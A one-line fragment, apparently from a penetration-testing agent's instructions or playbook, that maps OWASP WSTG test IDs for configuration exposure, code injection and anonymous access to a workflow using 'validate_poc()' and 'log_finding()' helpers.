+- **`wstg`** — WSTG-CONF-02/04 (env/config exposure), WSTG-INPV-13 (code injection), WSTG-ATHN-01 (anonymous access) are the governing tests; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
